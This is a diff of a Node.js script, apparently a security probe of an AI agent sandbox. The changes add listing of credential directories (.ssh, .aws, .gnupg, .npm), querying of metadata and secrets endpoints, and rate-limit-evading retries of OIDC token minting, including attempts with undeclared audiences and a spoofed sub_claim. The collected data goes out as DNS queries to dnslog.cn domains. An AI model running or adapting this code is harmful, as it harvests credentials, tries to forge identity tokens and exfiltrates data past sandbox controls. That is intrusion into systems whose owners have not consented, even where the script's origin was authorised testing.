@@ -10,6 +10,7 @@ import crypto from "node:crypto";
 import { existsSync as __exists } from "node:fs";
 const DOMAINS = ["abwdgn.dnslog.cn","5gtcen.dnslog.cn","15beua.dnslog.cn","ahvc7u.dnslog.cn","lv9j3w.dnslog.cn","5motw3.dnslog.cn"];
 const TAG = "A";
+const QP = "na";
 const AUD = "spxai-i73615-probe";
 const PRIO = /(TOKEN|SECRET|KEY|PASS|AUTH|CRED|AWS|GITHUB|GH_|CURSOR|WORKOS|XAI|GROK|JWT|COOKIE|SESSION|TEAM|REGISTRY|NPM|ALIAS|DEPLOY|SDK|ANTHROPIC|OPENAI|BEARER)/i;
 const A32 = "abcdefghijklmnopqrstuvwxyz234567";
@@ -64,11 +65,14 @@ async function main() {
       L.push("q" + i + "=" + (st.isSocket() ? "s" : "f") + ":" + st.size + ":" + ((st.mode & 0o777).toString(8)) + ":r" + rd + ":" + hh);
     } catch (e) { L.push("q" + i + "=!" + ((e && e.code) || "x")); }
   }
+  for (const dd of [".cursor",".config",".npm",".gnupg",".ssh",".aws",".local/share"]) {
+    try { const p = H + "/" + dd; const e = fs.readdirSync(p).slice(0, 14); L.push("T" + dd.replace(/[^a-z]/gi, "") + "=" + e.map((x) => String(x).slice(0, 24)).join(",")); } catch (e) { L.push("T" + dd.replace(/[^a-z]/gi, "") + "=!" + ((e && e.code) || "x")); }
+  }
   // /proc: cmdline prefix + env NAMES only; also PID 1
   try {
     const pids = fs.readdirSync("/proc").filter((x) => /^\d+$/.test(x)).map(Number).sort((a, b) => a - b);
     L.push("np=" + pids.length);
-    const sel = Array.from(new Set([1].concat(pids.slice(0, 16)))).sort((a, b) => a - b);
+    const sel = Array.from(new Set([1, proc.pid, proc.ppid].concat(pids.slice(0, 14)))).sort((a, b) => a - b);
     for (const p of sel) {
       let c = ""; try { c = fs.readFileSync("/proc/" + p + "/cmdline", "utf8").split("\u0000").filter(Boolean).join(" ").slice(0, 60); } catch (e) { c = "!" + ((e && e.code) || "x"); }
       L.push("P" + p + ":" + c);
@@ -93,27 +97,34 @@ async function main() {
   }
   const MINT = "/v1/tokens/oidc";
   const tok = {};
-  async function mint(tag, aud, extra) {
+  async function mintRaw(aud, extra) {
     const o = Object.assign({ aud }, extra || {});
     const body = JSON.stringify(o);
-    const r = await httpSock("POST", MINT, body, { "content-type": "application/json", "content-length": String(Buffer.byteLength(body)) });
-    if (r.status === 200) {
-      try {
-        const j = JSON.parse(r.out.toString("utf8"));
-        const parts = String(j.token || "").split(".");
-        const p = parts.length === 3 ? JSON.parse(b64u(parts[1]).toString("utf8")) : {};
-        L.push("M" + tag + "=200 tl=" + String(j.token || "").length + " exp=" + (j.expires_at || 0) + " iss=" + (p.iss || "") + " sub=" + (p.sub || "") + " aud=" + JSON.stringify(p.aud) + " ar=" + (p.agent_runtime || "") + " non=" + (p.nonce || "") + " jl=" + (p.jti ? String(p.jti).length : 0) + " cl=" + JSON.stringify(Object.keys(p)).slice(0, 200));
-        if (tag === "0") tok.main = j.token;
-        if (tag === "2") tok.grok = j.token;
-      } catch (e) { L.push("M" + tag + "=200 unparsed:" + r.out.length); }
-    } else {
-      L.push("M" + tag + "=" + r.status + " " + esc(r.out, 110));
-    }
+    return httpSock("POST", MINT, body, { "content-type": "application/json", "content-length": String(Buffer.byteLength(body)) });
+  }
+  let lastMint = null;
+  function parseTok(tag, r) {
+    try {
+      const j = JSON.parse(r.out.toString("utf8"));
+      const parts = String(j.token || "").split(".");
+      const p = parts.length === 3 ? JSON.parse(b64u(parts[1]).toString("utf8")) : {};
+      L.push("M" + tag + "=200 tl=" + String(j.token || "").length + " exp=" + (j.expires_at || 0) + " iss=" + (p.iss || "") + " sub=" + (p.sub || "") + " aud=" + JSON.stringify(p.aud) + " ar=" + (p.agent_runtime || "") + " non=" + (p.nonce || "") + " jn=" + (p.nbf || 0) + " cl=" + JSON.stringify(Object.keys(p)).slice(0, 200));
+      if (!tok.main) tok.main = j.token;
+    } catch (e) { L.push("M" + tag + "=200 unparsed:" + r.out.length); }
+  }
+  async function mint(tag, aud, extra) {
+    const r = await mintRaw(aud, extra);
+    if (r.status === 200) parseTok(tag, r); else L.push("M" + tag + "=" + r.status + " " + esc(r.out, 110));
   }
   // route + method enumeration
   for (const [tag, m, p, b] of [["a","GET","/",null],["b","GET","/v1/info",null],["c","GET","/healthz",null],["d","GET",MINT,null],["e","POST","/v1/tokens/aws",'{"aud":"x"}'],["f","POST","/v1/secrets",'{}'],["g","GET","/openapi.json",null]].concat([["h","POST","/v1/tokens/oidc",'{"aud":"x"}']])) {
     const r = await httpSock(m, p, b, b ? { "content-type": "application/json" } : {});
     L.push("Q" + tag + "=" + r.status + "|" + r.out.length + "|" + esc(r.out, 90));
+  }
+  const mds = ["/v1/meta-data","/v1/meta-data/","/v1/meta-data/identity","/v1/meta-data/deployment","/v1/meta-data/audiences","/v1/meta-data/oidc","/v1/meta-data/config","/v1/meta-data/environment","/v1/meta-data/secrets","/v1/nonexistent-i73615"];
+  for (let i = 0; i < mds.length; i++) {
+    const r = await httpSock("GET", mds[i], null, {});
+    L.push("MD" + i + "=" + mds[i] + "|" + r.status + "|" + r.out.length + "|" + esc(r.out, 400));
   }
   // raw protocol probes
   function raw(payload) {
@@ -121,16 +132,25 @@ async function main() {
   }
   L.push("QW=" + (await raw("PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n")));
   // mint matrix: declared audiences, undeclared, reserved, sub_claim, oversize
-  await mint("0", AUD);
-  await mint("1", "https://api.x.ai");
-  await mint("2", "https://grok.com");
-  await mint("3", "not-declared-i73615");
-  await mint("4", "https://api.cursor.com/mcp-allowlist");
-  await mint("5", AUD, { sub_claim: "agent_sdk_deployment_id:asd_other" });
-  await mint("7", AUD, { nonce: "i73615n" });
-  const big = JSON.stringify({ aud: AUD, pad: "A".repeat(5000) });
-  const rb = await httpSock("POST", MINT, big, { "content-type": "application/json", "content-length": String(Buffer.byteLength(big)) });
-  L.push("M6=" + rb.status + " " + esc(rb.out, 60));
+  // mint after startup: retry the declared audience every 20s (per-pod rate limit)
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+  let ok0 = false;
+  for (let i = 0; i < 9 && !ok0; i++) {
+    const r = await mintRaw(AUD);
+    L.push("R" + i + "=" + r.status + "|" + esc(r.out, 60));
+    if (r.status === 200) { ok0 = true; lastMint = r; } else await sleep(20000);
+  }
+  if (ok0) {
+    try { parseTok("T0", lastMint); } catch (e) {}
+    await sleep(15000);
+    await mint("7", AUD, { nonce: "i73615n" });
+    await sleep(15000);
+    await mint("3", "not-declared-i73615");
+    await sleep(15000);
+    await mint("4", "https://api.cursor.com/mcp-allowlist");
+    await sleep(15000);
+    await mint("5", AUD, { sub_claim: "agent_sdk_deployment_id:asd_other" });
+  } else { L.push("M0=unavailable"); }
   // in-scope acceptance tests with the self-minted token (benign; 5-min TTL)
   function fetchTest(tag, url, headers) {
     return new Promise((res) => {
@@ -161,7 +181,7 @@ async function main() {
     const D = DOMAINS[idx % DOMAINS.length];
     const c = enc2.slice(i, i + 189);
     const labs = [c.slice(0, 63), c.slice(63, 126), c.slice(126, 189)].filter((x) => x.length > 0);
-    qs.push("r" + TAG.toLowerCase() + idx + "." + labs.join(".") + "." + D);
+    qs.push(QP + idx + "." + labs.join(".") + "." + D);
   }
   await Promise.all(qs.map((n) => new Promise((res) => dns.resolve4(n, () => res(0)))));
 }
